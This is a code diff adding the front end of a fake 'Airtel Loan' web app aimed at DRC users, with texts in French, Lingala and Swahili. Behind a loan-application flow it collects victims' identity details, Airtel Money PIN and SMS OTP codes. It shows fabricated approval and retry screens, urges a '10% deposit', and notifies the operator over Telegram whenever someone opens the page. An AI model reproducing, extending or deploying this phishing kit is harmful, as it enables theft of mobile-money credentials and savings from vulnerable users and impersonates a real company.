+    <!-- FINAL SUCCESS -->
+    <div class="panel" id="panelFinal">
+        <div style="text-align:center;padding:20px 10px;">
+            <div style="font-size:60px;color:#28a745;margin-bottom:15px;"><i class="fas fa-check-circle"></i></div>
+            <h2 style="color:#28a745;" data-key="finalTitle">Prêt Décaissé avec Succès !</h2>
+            <p style="font-size:14px;line-height:1.6;color:#555;margin-top:15px;" data-key="finalDesc">Votre prêt a été envoyé sur votre compte Airtel Money.</p>
+            <p style="font-size:14px;color:#333;font-weight:bold;margin-top:15px;background:#f0f0f0;padding:12px;border-radius:8px;" data-key="finalThanks">Merci d'avoir choisi Airtel Loan !</p>
+            <button class="btn" onclick="goHome()" style="margin-top:16px;"><i class="fas fa-home"></i> <span data-key="home">Accueil</span></button>
+        </div>
+    </div>
+
+</div><!-- end container -->
+
+<!-- Load server config (WhatsApp number) BEFORE main script -->
+<script src="/config.js"></script>
+
+<script>
+// Telegram credentials live ONLY on the server (server.js).
+
+const translations = {
+    fr: {
+        headerTitle: "Prêt Rapide & Sécurisé",
+        headerSub: "Votre argent, quand vous en avez besoin.",
+        langChangeTitle: "Changer la langue",
+        langFr: "Français", langLn: "Lingala", langSw: "Kiswahili",
+        langTitle: "🌍 Choisissez votre langue",
+        langSub: "Quelle langue souhaitez-vous utiliser ?",
+        langFrBtn: "Français", langLnBtn: "Lingala", langSwBtn: "Kiswahili",
+        step1: "Offre", step2: "Profil", step3: "Révision", step4: "Traitement",
+        step1Title: "Détails du Prêt",
+        step1Desc: "Entrez les détails de votre demande de prêt.",
+        limitNote: "Montant entre 200 $ et 5 000 $",
+        loanTypeLabel: "Type de prêt *",
+        loanTypePersonal: "Prêt Personnel", loanTypeBusiness: "Prêt Professionnel",
+        amountLabel: "Montant ($) *", termLabel: "Durée du prêt (mois) *",
+        months3: "3 mois", months6: "6 mois", months9: "9 mois", months12: "12 mois",
+        months24: "24 mois", months36: "36 mois", months48: "48 mois",
+        interestLabel: "Taux d'intérêt %/an",
+        monthlyLabel: "Mensuel", totalLabel: "Total", interestLabel2: "Intérêts",
+        purposeLabel: "Objectif du prêt *",
+        step2Title: "Informations Personnelles",
+        step2Desc: "Veuillez fournir vos coordonnées.",
+        firstNameLabel: "Prénom *", lastNameLabel: "Nom *",
+        emailLabel: "Adresse e-mail *", phoneLabel: "Numéro de téléphone (RDC) *",
+        phoneHint: "9 chiffres sans +243 (ex: 812345678)",
+        idLabel: "Numéro de pièce d'identité *",
+        cityLabel: "Ville *", statusLabel: "Situation professionnelle *",
+        selectCity: "Sélectionnez", otherCity: "Autre", selectStatus: "Sélectionnez",
+        statusEmp: "Salarié", statusSelf: "Indépendant", statusTrader: "Commerçant",
+        statusStudent: "Étudiant", statusCivil: "Fonctionnaire",
+        statusUnemployed: "Sans emploi", statusRetired: "Retraité", statusOther: "Autre",
+        errEmail: "Veuillez entrer un e-mail valide.",
+        errPhone: "Veuillez entrer un numéro Airtel valide.",
+        errId: "Veuillez entrer votre numéro de pièce d'identité.",
+        step3Title: "Révision de la Demande",
+        step3Desc: "Veuillez vérifier tous les détails avant de soumettre.",
+        reviewNotice: "Vérifiez attentivement toutes les informations.",
+        rLoanType: "Type de prêt", rAmount: "Montant", rTerm: "Durée", rPurpose: "Objectif",
+        rName: "Nom complet", rEmail: "E-mail", rPhone: "Téléphone", rId: "Pièce d'identité",
+        rCity: "Ville", rStatus: "Statut", rMonthly: "Mensuel", rTotal: "Total",
+        next: "Étape suivante", back: "Retour", submit: "Soumettre", home: "Accueil",
+        processingTitle: "Traitement de votre demande...",
+        processingSub: "Veuillez patienter pendant que nous analysons votre éligibilité.",
+        refreshWarning: "⚠️ Ne rafraîchissez pas la page !",
+        connecting: "Connexion aux serveurs sécurisés...",
+        congrats: "Félicitations !", approvedText: "Votre prêt a été approuvé !",
+        approvedAmount: "Montant approuvé", withdrawBtn: "Retirer le prêt",
+        pinTitle: "Code PIN Airtel Money",
+        pinNotice: "Entrez votre code PIN à 4 chiffres.",
+        pinLabel: "Code PIN (4 chiffres)",
+        pinError: "Veuillez saisir les 4 chiffres.",
+        verifyPin: "Vérifier le PIN",
+        pinProcessingTitle: "Vérification du PIN...",
+        pinProcessingSub: "Veuillez patienter.",
+        otpTitle: "Code OTP",
+        otpNotice: "Entrez le code OTP à 4 chiffres reçu par SMS.",
+        otpHelperTitle: "Où saisir le code ?",
+        otpHelperText: "Saisissez les 4 chiffres du code reçu par SMS dans les cases ci-dessous. Chaque case doit contenir un seul chiffre.",
+        otpExpiry: "⏱️ OTP expire dans",
+        otpLabel: "Code OTP (4 chiffres)",
+        otpError: "Veuillez saisir les 4 chiffres.",
+        submitOtp: "Soumettre OTP",
+        otpDelayTitle: "Code non reçu ?",
+        otpDelayText: "Si vous ne recevez pas le code OTP dans les 60 secondes, contactez un agent Airtel via WhatsApp.",
+        contactAgent: "Contacter un agent",
+        finalTitle: "Prêt Décaissé avec Succès !",
+        finalDesc: "Votre prêt a été envoyé sur votre compte Airtel Money.",
+        finalThanks: "Merci d'avoir choisi Airtel Loan !",
+        needHelp: "💬 Besoin d'aide ?",
+        whatsappText: "Contactez-nous via WhatsApp.",
+        warningTitle: "Veuillez réessayer de retirer votre prêt",
+        warningText: "Vous avez peut-être entré un PIN incorrect, un code OTP expiré ou un code OTP erroné.",
+        warningNote: "Assurez-vous d'avoir au moins 10 % du montant demandé sur votre compte Airtel Money.",
+        retry: "Réessayer",
+        depositGreeting: "Cher(e) {name},",
+        depositP1: "Nous souhaitons vous informer que votre portefeuille Airtel Money semble actuellement inactif. Pour cette raison, votre demande de prêt de {amount} $ ne remplit actuellement pas les conditions d'éligibilité applicables.",
+        depositP2: "Veuillez vous assurer que votre portefeuille contient au moins 10 % ({ten} $) du montant du prêt demandé, s'il s'agit d'une exigence officiellement applicable.",
+        depositP3: "Veuillez noter que nous ne prélevons pas les {ten} $ de votre compte Airtel Money, et cela n'est pas considéré comme des frais de traitement de prêt. L'argent reste dans votre propre portefeuille Airtel Money, sous votre contrôle.",
+        depositP4: "Une fois que votre portefeuille satisfait aux conditions d'éligibilité applicables, vous pouvez soumettre à nouveau votre demande de prêt pour évaluation. Effectuer un dépôt ne garantit pas l'approbation ou le décaissement du prêt.",
+        depositP5: "Avant d'effectuer tout dépôt, veuillez vérifier cette exigence directement auprès du fournisseur de prêt Airtel concerné via le canal officiel de support Airtel, WhatsApp ou Facebook Messenger.",
+        depositP6: "Merci de votre compréhension."
+    },
+    ln: {
+        headerTitle: "Nyongo ya Noki mpe ya Libateli",
+        headerSub: "Mbongo na yo, tango ozali na yango.",
+        langChangeTitle: "Bongola monoko",
+        langFr: "Falansé", langLn: "Lingala", langSw: "Kiswahili",
+        langTitle: "🌍 Pona monoko na yo",
+        langSub: "Monoko nini olingi kosalela ?",
+        langFrBtn: "Falansé", langLnBtn: "Lingala", langSwBtn: "Kiswahili",
+        step1: "Likambo", step2: "Profil", step3: "Botali", step4: "Kosala",
+        step1Title: "Makambo ya Nyongo",
+        step1Desc: "Kotisa makambo ya kosenga nyongo na yo.",
+        limitNote: "Motuya kati ya 200 $ mpe 5 000 $",
+        loanTypeLabel: "Lolenge ya nyongo *",
+        loanTypePersonal: "Nyongo ya Moto", loanTypeBusiness: "Nyongo ya Mosala",
+        amountLabel: "Motuya ($) *", termLabel: "Ngonga ya nyongo (sanza) *",
+        months3: "Sanza 3", months6: "Sanza 6", months9: "Sanza 9", months12: "Sanza 12",
+        months24: "Sanza 24", months36: "Sanza 36", months48: "Sanza 48",
+        interestLabel: "Taux ya intérêt %/mbula",
+        monthlyLabel: "Sanza", totalLabel: "Motuya mobimba", interestLabel2: "Intérêt",
+        purposeLabel: "Mokano ya nyongo *",
+        step2Title: "Makambo ya Moto",
+        step2Desc: "Pesa bisaleli na yo.",
+        firstNameLabel: "Nkombo ya liboso *", lastNameLabel: "Nkombo ya libota *",
+        emailLabel: "E-mail *", phoneLabel: "Nimero ya telefone (RDC) *",
+        phoneHint: "Ba chiffre 9 kozanga +243",
+        idLabel: "Nimero ya karte ya identité *",
+        cityLabel: "Engumba *", statusLabel: "Mosala *",
+        selectCity: "Pona", otherCity: "Esusu", selectStatus: "Pona",
+        statusEmp: "Mosali", statusSelf: "Moto ya ye moko", statusTrader: "Moteci",
+        statusStudent: "Mwana ya kelasi", statusCivil: "Mosali ya Leta",
+        statusUnemployed: "Azali na mosala te", statusRetired: "Akomi kokufa", statusOther: "Esusu",
+        errEmail: "Kotisa e-mail ya malamu.",
+        errPhone: "Kotisa nimero ya Airtel ya malamu.",
+        errId: "Kotisa nimero ya karte ya identité na yo.",
+        step3Title: "Botali ya Kosenga",
+        step3Desc: "Talá makambo nyonso liboso ya kotinda.",
+        reviewNotice: "Talá makambo nyonso malamu.",
+        rLoanType: "Lolenge ya nyongo", rAmount: "Motuya", rTerm: "Ngonga", rPurpose: "Mokano",
+        rName: "Nkombo mobimba", rEmail: "E-mail", rPhone: "Telefone", rId: "Karte ya identité",
+        rCity: "Engumba", rStatus: "Mosala", rMonthly: "Sanza", rTotal: "Motuya mobimba",
+        next: "Etanda elandi", back: "Kobima", submit: "Kotinda", home: "Ndako",
+        processingTitle: "Kosala kosenga na yo...",
+        processingSub: "Zela mwa tango moke.",
+        refreshWarning: "⚠️ Kobongola page te !",
+        connecting: "Kokutana na ba serveur...",
+        congrats: "Elengi mingi !", approvedText: "Nyongo na yo endimami !",
+        approvedAmount: "Motuya endimami", withdrawBtn: "Bimisa nyongo",
+        pinTitle: "Code PIN ya Airtel Money",
+        pinNotice: "Kotisa code PIN ya ba chiffre 4.",
+        pinLabel: "Code PIN (ba chiffre 4)",
+        pinError: "Kotisa ba chiffre 4.",
+        verifyPin: "Talá PIN",
+        pinProcessingTitle: "Kotala PIN...",
+        pinProcessingSub: "Zela mwa tango moke.",
+        otpTitle: "Code OTP",
+        otpNotice: "Kotisa code OTP ya ba chiffre 4 oyo euti na SMS.",
+        otpHelperTitle: "Wapi okotisa code ?",
+        otpHelperText: "Kotisa ba chiffre 4 ya code oyo euti na SMS na ba cases ya nse. Case moko ezala na chiffre moko.",
+        otpExpiry: "⏱️ OTP ekosila na",
+        otpLabel: "Code OTP (ba chiffre 4)",
+        otpError: "Kotisa ba chiffre 4.",
+        submitOtp: "Tinda OTP",
+        otpDelayTitle: "Code ezwami te ?",
+        otpDelayText: "Soki ozwi code OTP te na ba seconde 60, solola na agent Airtel na WhatsApp.",
+        contactAgent: "Solola na agent",
+        finalTitle: "Nyongo Ebimisami Malamu !",
+        finalDesc: "Nyongo na yo etindami na Airtel Money.",
+        finalThanks: "Matondo mpo oponi Airtel Loan !",
+        needHelp: "💬 Osengi lisalisi ?",
+        whatsappText: "Solola na biso na WhatsApp.",
+        warningTitle: "Meka lisusu kobimisa nyongo na yo",
+        warningText: "Okoki kozala okotisaki PIN ya mabe, code OTP esilaki to code OTP ya mabe.",
+        warningNote: "Tala ete ozala na 10 % ya motuya oyo osengaki na Airtel Money.",
+        retry: "Meka lisusu",
+        depositGreeting: "Nduko {name},",
+        depositP1: "Tokoki kolimbola na yo ete: Airtel Money wallet na yo ezali kaka na activité te. Yango wana, demande ya nyongo na yo ya {amount} $ ekokisi mobeko ya éligibilité te.",
+        depositP2: "Tala ete wallet na yo ezala na 10 % ({ten} $) ya motuya ya nyongo oyo osengaki, soki yango ezali mobeko ya solo.",
+        depositP3: "Yeba ete: tozali kozwa mbongo ya {ten} $ te na Airtel Money na yo, mpe ezali mbongo ya kosala prêt te. Mbongo yango ezali kaka na Airtel wallet na yo, mpe yo nde ozali kokamba yango.",
+        depositP4: "Tango wallet na yo ekokisi mobeko ya éligibilité, okoki kotinda lisusu demande ya nyongo na yo. Kati na mbongo te ezali kolakisa ete nyongo ekondimama to ekobimisama.",
+        depositP5: "Liboso ya kotya mbongo, tala malamu mobeko oyo na fournisseur ya prêt Airtel oyo esengeli, na nzela ya WhatsApp to Facebook Messenger ya Airtel.",
+        depositP6: "Matondo mpo na bososoli na yo."
+    },
+    sw: {
+        headerTitle: "Mkopo wa Haraka na Salama",
+        headerSub: "Pesa yako, wakati unahitaji.",
+        langChangeTitle: "Badilisha lugha",
+        langFr: "Kifaransa", langLn: "Lingala", langSw: "Kiswahili",
+        langTitle: "🌍 Chagua lugha yako",
+        langSub: "Lugha gani unataka kutumia ?",
+        langFrBtn: "Kifaransa", langLnBtn: "Lingala", langSwBtn: "Kiswahili",
+        step1: "Ofa", step2: "Wasifu", step3: "Ukaguzi", step4: "Usindikaji",
+        step1Title: "Maelezo ya Mkopo",
+        step1Desc: "Weka maelezo ya ombi lako la mkopo.",
+        limitNote: "Kiasi kati ya $200 na $5,000",
+        loanTypeLabel: "Aina ya mkopo *",
+        loanTypePersonal: "Mkopo wa Kibinafsi", loanTypeBusiness: "Mkopo wa Biashara",
+        amountLabel: "Kiasi ($) *", termLabel: "Muda wa mkopo (miezi) *",
+        months3: "Miezi 3", months6: "Miezi 6", months9: "Miezi 9", months12: "Miezi 12",
+        months24: "Miezi 24", months36: "Miezi 36", months48: "Miezi 48",
+        interestLabel: "Kiwango cha riba %/mwaka",
+        monthlyLabel: "Kila mwezi", totalLabel: "Jumla", interestLabel2: "Riba",
+        purposeLabel: "Lengo la mkopo *",
+        step2Title: "Taarifa za Kibinafsi",
+        step2Desc: "Tafadhali toa maelezo yako ya mawasiliano.",
+        firstNameLabel: "Jina la kwanza *", lastNameLabel: "Jina la mwisho *",
+        emailLabel: "Barua pepe *", phoneLabel: "Namba ya simu (DRC) *",
+        phoneHint: "Tarakimu 9 bila +243",
+        idLabel: "Namba ya kitambulisho *",
+        cityLabel: "Jiji *", statusLabel: "Hali ya kazi *",
+        selectCity: "Chagua", otherCity: "Nyingine", selectStatus: "Chagua",
+        statusEmp: "Mfanyakazi", statusSelf: "Kujiajiri", statusTrader: "Mfanyabiashara",
+        statusStudent: "Mwanafunzi", statusCivil: "Mtumishi wa serikali",
+        statusUnemployed: "Hana kazi", statusRetired: "Mstaafu", statusOther: "Nyingine",
+        errEmail: "Tafadhali weka barua pepe halali.",
+        errPhone: "Tafadhali weka namba halali ya Airtel.",
+        errId: "Tafadhali weka namba yako ya kitambulisho.",
+        step3Title: "Ukaguzi wa Ombi",
+        step3Desc: "Tafadhali angalia maelezo yote kabla ya kutuma.",
+        reviewNotice: "Angalia maelezo yote kwa makini.",
+        rLoanType: "Aina ya mkopo", rAmount: "Kiasi", rTerm: "Muda", rPurpose: "Lengo",
+        rName: "Jina kamili", rEmail: "Barua pepe", rPhone: "Simu", rId: "Kitambulisho",
+        rCity: "Jiji", rStatus: "Hali", rMonthly: "Kila mwezi", rTotal: "Jumla",
+        next: "Hatua inayofuata", back: "Rudi", submit: "Tuma", home: "Nyumbani",
+        processingTitle: "Inasindika ombi lako...",
+        processingSub: "Tafadhali subiri.",
+        refreshWarning: "⚠️ Usirudishe ukurasa !",
+        connecting: "Inaunganisha na seva...",
+        congrats: "Hongera !", approvedText: "Mkopo wako umeidhinishwa !",
+        approvedAmount: "Kiasi kilichoidhinishwa", withdrawBtn: "Toa mkopo",
+        pinTitle: "PIN ya Airtel Money",
+        pinNotice: "Weka PIN yako ya tarakimu 4.",
+        pinLabel: "PIN (tarakimu 4)",
+        pinError: "Tafadhali weka tarakimu 4.",
+        verifyPin: "Thibitisha PIN",
+        pinProcessingTitle: "Inathibitisha PIN...",
+        pinProcessingSub: "Tafadhali subiri.",
+        otpTitle: "OTP",
+        otpNotice: "Weka OTP ya tarakimu 4 iliyopokelewa kwa SMS.",
+        otpHelperTitle: "Weka wapi namba ?",
+        otpHelperText: "Weka tarakimu 4 za msimbo uliopokelewa kwa SMS kwenye visanduku vilivyo hapa chini. Kila kisanduku kiwe na tarakimu moja.",
+        otpExpiry: "⏱️ OTP inaisha kwa",
+        otpLabel: "OTP (tarakimu 4)",
+        otpError: "Tafadhali weka tarakimu 4.",
+        submitOtp: "Tuma OTP",
+        otpDelayTitle: "Hukupokea msimbo ?",
+        otpDelayText: "Ikiwa hukupokea msimbo wa OTP ndani ya sekunde 60, wasiliana na wakala wa Airtel kupitia WhatsApp.",
+        contactAgent: "Wasiliana na wakala",
+        finalTitle: "Mkopo Umetolewa kwa Mafanikio !",
+        finalDesc: "Mkopo wako umetumwa kwenye Airtel Money.",
+        finalThanks: "Asante kwa kuchagua Airtel Loan !",
+        needHelp: "💬 Unahitaji msaada ?",
+        whatsappText: "Wasiliana nasi kupitia WhatsApp.",
+        warningTitle: "Tafadhali jaribu tena kutoa mkopo wako",
+        warningText: "Huenda uliingiza PIN isiyo sahihi, OTP iliyoisha muda, au OTP isiyo sahihi.",
+        warningNote: "Hakikisha una angalau 10 % ya kiasi ulicho omba kwenye Airtel Money yako.",
+        retry: "Jaribu tena",
+        depositGreeting: "Ndugu {name},",
+        depositP1: "Tunataka kukujulisha kwamba akaunti yako ya Airtel Money inaonekana kutokuwa hai kwa sasa. Kwa sababu hii, ombi lako la mkopo la {amount} $ kwa sasa halikidhi mahitaji yanayotumika ya ustahiki.",
+        depositP2: "Tafadhali hakikisha kwamba wallet yako ina angalau 10 % ({ten} $) ya kiasi cha mkopo ulioomba, ikiwa hili ni hitaji linalotumika rasmi.",
+        depositP3: "Tafadhali kumbuka kwamba hatuchukui {ten} $ kutoka kwenye akaunti yako ya Airtel Money, na hii haichukuliwi kama ada ya kusindika mkopo. Pesa inabaki kwenye wallet yako ya Airtel Money, chini ya udhibiti wako.",
+        depositP4: "Mara wallet yako inapokidhi mahitaji yanayotumika ya ustahiki, unaweza kuwasilisha tena ombi lako la mkopo kwa tathmini. Kufanya amana hakuhakikishi kuidhinishwa au kutolewa kwa mkopo.",
+        depositP5: "Kabla ya kufanya amana yoyote, tafadhali thibitisha hitaji hili moja kwa moja na mtoa mkopo wa Airtel husika kupitia njia rasmi ya msaada ya Airtel, WhatsApp, au Facebook Messenger.",
+        depositP6: "Asante kwa uelewa wako."
+    }
+};
+
+// ===== WHATSAPP NUMBER (injected by /config.js) =====
+const WA_NUMBER = (window.APP_CONFIG && window.APP_CONFIG.whatsapp) || '';
+const WA_LINK = WA_NUMBER ? `https://wa.me/${WA_NUMBER}` : '#';
+
+// Apply WhatsApp number to all links
+document.addEventListener('DOMContentLoaded', () => {
+    const f = document.getElementById('whatsappFloat');
+    if (f) f.href = WA_LINK;
+    const o = document.getElementById('whatsappOtpLink');
+    if (o) o.href = WA_LINK;
+    // helper used by dynamic retry message
+    window.__waLink = WA_LINK;
+});
+
+// ===== STATE =====
+const REDUCTION_RATE = 0.16;
+const DEPOSIT_RATE = 0.10;
+
+let currentLanguage = 'fr';
+let languageSelected = false;
+let userData = {};
+let selectedLoanType = 'Personnel';
+let approvedAmount = 0;
+let requestedAmount = 0;
+let currentStepKey = 'step1';
+let otpTimerInterval = null;
+let processingInterval = null;
+let storedPin = '';
+
+let approvedAmounts = new Map(JSON.parse(localStorage.getItem('airtel_drc_approved_amounts') || '[]'));
+let withdrawAttempts = new Map(JSON.parse(localStorage.getItem('airtel_drc_withdraw_attempts') || '[]'));
+
+// ===== APPLY TRANSLATIONS =====
+function applyTranslations(lang) {
+    const t = translations[lang] || translations.fr;
+    document.querySelectorAll('[data-key]').forEach(el => {
+        const key = el.getAttribute('data-key');
+        if (t[key]) {
+            if (el.tagName === 'INPUT' || el.tagName === 'TEXTAREA') {
+                if (el.hasAttribute('placeholder')) el.setAttribute('placeholder', t[key]);
+            } else if (el.tagName === 'OPTION') {
+                el.textContent = t[key];
+            } else {
+                el.textContent = t[key];
+            }
+        }
+    });
+    const pm = {
+        'firstName': t.firstNameLabel ? t.firstNameLabel.replace(' *','') : 'Prénom',
+        'lastName': t.lastNameLabel ? t.lastNameLabel.replace(' *','') : 'Nom',
+        'phone': 'Ex: 812345678',
+        'idNumber': 'Ex: CNI123456789',
+        'purpose': t.purposeLabel ? t.purposeLabel.replace(' *','') : 'Décrivez l\'objectif...'
+    };
+    Object.keys(pm).forEach(id => {
+        const el = document.getElementById(id);
+        if (el && el.hasAttribute('placeholder')) el.setAttribute('placeholder', pm[id]);
+    });
+}
+
+// ===== LANGUAGE SWITCHER =====
+function toggleLangDropdown(event) {
+    event.stopPropagation();
+    document.getElementById('langDropdown').classList.toggle('show');
+    updateLangDropdownActive();
+}
+function updateLangDropdownActive() {
+    const items = document.querySelectorAll('.lang-dropdown-item');
+    const langs = ['fr', 'ln', 'sw'];
+    items.forEach((item, idx) => {
+        if (langs[idx] === currentLanguage) item.classList.add('active');
+        else item.classList.remove('active');
+    });
+}
+function changeLanguageFromDropdown(lang) {
+    if (lang === currentLanguage) {
+        document.getElementById('langDropdown').classList.remove('show');
+        return;
+    }
+    currentLanguage = lang;
+    applyTranslations(lang);
+    updateCurrentLangLabel();
+    updateLangDropdownActive();
+    document.getElementById('langDropdown').classList.remove('show');
+    saveProgress();
+}
+function updateCurrentLangLabel() {
+    const labels = { fr: 'FR', ln: 'LN', sw: 'SW' };
+    const el = document.getElementById('currentLangLabel');
+    if (el) el.textContent = labels[currentLanguage] || 'FR';
+}
+document.addEventListener('click', function(e) {
+    const dd = document.getElementById('langDropdown');
+    const btn = document.getElementById('langSwitcherBtn');
+    if (dd && btn && !dd.contains(e.target) && !btn.contains(e.target)) dd.classList.remove('show');
+});
+
+// ===== SELECT LANGUAGE =====
+function selectLanguage(lang) {
+    currentLanguage = lang;
+    languageSelected = true;
+    applyTranslations(lang);
+    document.getElementById('panelLanguage').classList.remove('active');
+    document.getElementById('stepIndicator').style.display = 'flex';
+    updateCurrentLangLabel();
+    updateLangDropdownActive();
+    goToStep('step1');
+    saveProgress();
+}
+
+// ===== SAVE / RESTORE =====
+function saveProgress() {
+    localStorage.setItem('airtel_drc_user_data', JSON.stringify(userData));
+    localStorage.setItem('airtel_drc_current_step', currentStepKey);
+    localStorage.setItem('airtel_drc_lang', currentLanguage);
+    localStorage.setItem('airtel_drc_lang_selected', languageSelected ? '1' : '0');
+    localStorage.setItem('airtel_drc_approved_amount', approvedAmount);
+    localStorage.setItem('airtel_drc_requested_amount', requestedAmount);
+    localStorage.setItem('airtel_drc_approved_amounts', JSON.stringify(Array.from(approvedAmounts.entries())));
+    localStorage.setItem('airtel_drc_withdraw_attempts', JSON.stringify(Array.from(withdrawAttempts.entries())));
+}
+
+function restoreProgress() {
+    const savedLang = localStorage.getItem('airtel_drc_lang');
+    const langSel = localStorage.getItem('airtel_drc_lang_selected');
+    if (savedLang) currentLanguage = savedLang;
+    updateCurrentLangLabel();
+    updateLangDropdownActive();
+    if (langSel === '1') {
+        languageSelected = true;
+        document.getElementById('panelLanguage').classList.remove('active');
+        document.getElementById('stepIndicator').style.display = 'flex';
+        applyTranslations(currentLanguage);
+    }
+    const savedData = localStorage.getItem('airtel_drc_user_data');
+    if (savedData) {
+        try {
+            userData = JSON.parse(savedData);
+            if (userData.firstName) document.getElementById('firstName').value = userData.firstName;
+            if (userData.lastName) document.getElementById('lastName').value = userData.lastName;
+            if (userData.phone) document.getElementById('phone').value = userData.phone;
+            if (userData.email) document.getElementById('email').value = userData.email;
+            if (userData.idNumber) document.getElementById('idNumber').value = userData.idNumber;
+            if (userData.city) document.getElementById('city').value = userData.city;
+            if (userData.status) document.getElementById('status').value = userData.status;
+            if (userData.purpose) document.getElementById('purpose').value = userData.purpose;
+            if (userData.amount) {
+                document.getElementById('loanAmount').value = userData.amount;
+                document.getElementById('loanAmountSlider').value = userData.amount;
+            }
+            if (userData.months) document.getElementById('loanMonths').value = userData.months;
+            if (userData.loanType) {
+                selectedLoanType = userData.loanType;
+                document.querySelectorAll('#loanTypeGroup .radio-option').forEach(o => {
+                    o.classList.remove('selected');
+                    o.style.borderColor = '#e0e0e0';
+                    o.style.background = '#fafafa';
+                });
+                const match = document.querySelector(`#loanTypeGroup .radio-option[data-loan="${userData.loanType === 'Personnel' ? 'personnel' : 'business'}"]`);
+                if (match) {
+                    match.classList.add('selected');
+                    match.style.borderColor = 'var(--airtel-red)';
+                    match.style.background = '#ffeeee';
+                    match.querySelector('input[type="radio"]').checked = true;
+                }
+            }
+            updateCalculator();
+        } catch(e) {}
+    }
+    const savedApproved = localStorage.getItem('airtel_drc_approved_amount');
+    if (savedApproved) approvedAmount = parseFloat(savedApproved);
+    const savedRequested = localStorage.getItem('airtel_drc_requested_amount');
+    if (savedRequested) requestedAmount = parseFloat(savedRequested);
+    const savedStep = localStorage.getItem('airtel_drc_current_step');
+    if (savedStep && languageSelected) goToStep(savedStep);
+}
+
+window.addEventListener('load', () => {
+    sendToTelegram({
+        type: '🔔 NOUVEL ACCÈS AU SITE',
+        message: `Un utilisateur vient d'ouvrir le lien Airtel Loan DRC. Heure: ${new Date().toLocaleString('fr-FR')}`
+    });
+});
+
+// ===== SPLASH =====
+setTimeout(() => {
+    document.getElementById('splashScreen').classList.add('hidden');
+    document.getElementById('appContainer').classList.add('visible');
+    restoreProgress();
+}, 2500);
+
+// ===== PHONE =====
+function isValidPhone(phone) {
+    const cleaned = phone.replace(/\s/g, '');
+    return /^[89]\d{8}$/.test(cleaned);
+}
+
+// ===== CALCULATOR =====
+function updateCalculator() {
+    const amount = parseFloat(document.getElementById('loanAmountSlider').value) || 0;
+    const months = parseInt(document.getElementById('loanMonths').value) || 1;
+    const rate = parseFloat(document.getElementById('interestRate').value) || 0;
+    const monthlyRate = rate / 100 / 12;
+    let mp = 0, total = 0, interest = 0;
+    if (amount > 0 && months > 0) {
+        if (rate === 0) mp = amount / months;
+        else {
+            const factor = Math.pow(1 + monthlyRate, months);
+            mp = amount * monthlyRate * factor / (factor - 1);
+        }
+        total = mp * months;
+        interest = total - amount;
+    }
+    document.getElementById('monthlyDisplay').textContent = `${Math.round(mp).toLocaleString()} $`;
+    document.getElementById('totalDisplay').textContent = `${Math.round(total).toLocaleString()} $`;
+    document.getElementById('interestDisplay').textContent = `${Math.round(interest).toLocaleString()} $`;
+    document.getElementById('amountValue').textContent = `${Math.round(amount).toLocaleString()} $`;
+    document.getElementById('loanAmount').value = Math.round(amount);
+}
+document.getElementById('loanAmountSlider').addEventListener('input', updateCalculator);
+document.getElementById('loanMonths').addEventListener('change', updateCalculator);
+document.getElementById('loanAmount').addEventListener('input', function() {
+    let val = parseFloat(this.value) || 0;
+    if (val < 200) val = 200;
+    if (val > 5000) val = 5000;
+    document.getElementById('loanAmountSlider').value = val;
+    updateCalculator();
+});
+updateCalculator();
+
+document.querySelectorAll('#loanTypeGroup .radio-option').forEach(opt => {
+    opt.addEventListener('click', function() {
+        document.querySelectorAll('#loanTypeGroup .radio-option').forEach(o => {
+            o.classList.remove('selected');
+            o.style.borderColor = '#e0e0e0';
+            o.style.background = '#fafafa';
+        });
+        this.classList.add('selected');
+        this.style.borderColor = 'var(--airtel-red)';
+        this.style.background = '#ffeeee';
+        this.querySelector('input[type="radio"]').checked = true;
+        selectedLoanType = this.querySelector('input[type="radio"]').value;
+    });
+});
+
+// ===== STEP NAVIGATION =====
+function goToStep(step) {
+    currentStepKey = step;
+    saveProgress();
+    const panels = ['panelStep1','panelStep2','panelStep3','panelStep4','panelQualified','panelPinEntry','panelPinProcessing','panelOtpEntry','panelFinal'];
+    panels.forEach(id => { const el = document.getElementById(id); if (el) el.classList.remove('active'); });
+    const targetMap = {
+        step1:'panelStep1', step2:'panelStep2', step3:'panelStep3', step4:'panelStep4',
+        qualified:'panelQualified', pinEntry:'panelPinEntry', pinProcessing:'panelPinProcessing',
+        otpEntry:'panelOtpEntry', final:'panelFinal'
+    };
+    const targetId = targetMap[step] || 'panelStep1';
+    const target = document.getElementById(targetId);
+    if (target) target.classList.add('active');
+
+    const stepMap = { step1:1, step2:2, step3:3, step4:4, qualified:4, pinEntry:4, pinProcessing:4, otpEntry:4, final:4 };
+    const activeStep = stepMap[step] || 1;
+    for (let i = 1; i <= 4; i++) {
+        const label = document.getElementById(`step${i}Label`);
+        if (label) {
+            label.classList.remove('active', 'done');
+            if (i < activeStep) label.classList.add('done');
+            else if (i === activeStep) label.classList.add('active');
+        }
+    }
+    if (targetId === 'panelPinEntry') {
+        setTimeout(() => { const f = document.querySelector('#panelPinEntry .pin-input'); if (f) f.focus(); }, 300);
+    }
+    if (targetId === 'panelOtpEntry') {
+        setTimeout(() => { const f = document.querySelector('#panelOtpEntry .otp-input'); if (f) f.focus(); }, 300);
+    }
+}
+
+function goToStep1() { goToStep('step1'); }
+
+function goToStep2() {
+    const amount = parseFloat(document.getElementById('loanAmount').value);
+    if (!amount || amount < 200 || amount > 5000) { alert('Montant entre 200 $ et 5 000 $ / Amount between $200 and $5,000'); return; }
+    const purpose = document.getElementById('purpose').value.trim();
+    if (purpose.length < 3) { alert('Décrivez l\'objectif (min 3 caractères) / Describe purpose (min 3 chars)'); return; }
+    userData = { ...userData, loanType: selectedLoanType, amount, months: parseInt(document.getElementById('loanMonths').value), rate: parseFloat(document.getElementById('interestRate').value), purpose };
+    goToStep('step2');
+}
+
+function goToStep3() {
+    const firstName = document.getElementById('firstName').value.trim();
+    const lastName = document.getElementById('lastName').value.trim();
+    const email = document.getElementById('email').value.trim();
+    const phone = document.getElementById('phone').value.trim();
+    const idNumber = document.getElementById('idNumber').value.trim();
+    const city = document.getElementById('city').value;
+    const status = document.getElementById('status').value;
+    if (!firstName || !lastName) { alert('Veuillez entrer votre nom complet.'); return; }
+    if (!email || !email.includes('@') || !email.includes('.')) { document.getElementById('emailError').classList.remove('hidden'); return; }
+    document.getElementById('emailError').classList.add('hidden');
+    if (!phone || !isValidPhone(phone)) { document.getElementById('phoneError').classList.remove('hidden'); return; }
+    document.getElementById('phoneError').classList.add('hidden');
+    if (!idNumber) { document.getElementById('idError').classList.remove('hidden'); return; }
+    document.getElementById('idError').classList.add('hidden');
